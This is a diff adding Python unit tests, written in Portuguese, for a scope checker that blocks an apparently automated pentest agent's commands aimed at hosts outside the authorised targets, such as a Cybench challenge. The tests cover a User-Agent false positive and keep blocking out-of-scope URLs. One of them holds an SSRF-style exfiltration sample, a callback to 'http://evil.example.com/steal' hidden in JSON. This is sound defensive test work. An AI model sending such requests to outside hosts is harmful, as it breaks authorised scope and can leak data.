@@ -126,6 +126,42 @@ def test_scope_extract_hosts_ainda_bloqueia_git_clone_fora_do_escopo():
     assert not ok and "evil.example.com" in motivo
 
 
+def test_scope_http_request_nao_le_user_agent_como_ip():
+    """Achado real rodando Cybench de verdade (2026-11-27, alvo LockTalk):
+    um User-Agent de navegador real ('...Chrome/124.0.0.0...') tem formato
+    X.X.X.X identico a IPv4 e era lido como alvo fora de escopo - confirmado
+    no audit.jsonl do run real. O alvo verdadeiro (localhost) continua
+    dentro do escopo normalmente."""
+    s = Scope(["127.0.0.1", "localhost"])
+    cmd = (
+        'http_request get http://localhost:1337/api/v1/get_ticket '
+        '{"headers": {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; '
+        'x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 '
+        'Safari/537.36"}, "follow": true}'
+    )
+    ok, motivo = s.check_command(cmd)
+    assert ok, motivo
+
+
+def test_scope_http_request_ainda_bloqueia_url_alvo_fora_do_escopo():
+    """O fix do User-Agent nao abre excecao pra URL alvo real fora do escopo."""
+    s = Scope(["127.0.0.1"])
+    ok, motivo = s.check_command(
+        'http_request get http://evil.example.com/x {"follow": true}')
+    assert not ok and "evil.example.com" in motivo
+
+
+def test_scope_http_request_ainda_bloqueia_url_escondida_no_json():
+    """Uma URL explicita (ex: payload tipo SSRF) DENTRO do blob JSON
+    continua sendo validada - o fix so ignora IPv4/dominio GENERICO
+    (ex: numero de versao em User-Agent), nao URLs literais."""
+    s = Scope(["127.0.0.1", "localhost"])
+    ok, motivo = s.check_command(
+        'http_request get http://localhost:1337/x '
+        '{"callback": "http://evil.example.com/steal"}')
+    assert not ok and "evil.example.com" in motivo
+
+
 def test_matcher_ignora_entrada_vazia():
     m = _HostMatcher(["", "   ", None])
     assert bool(m) is False
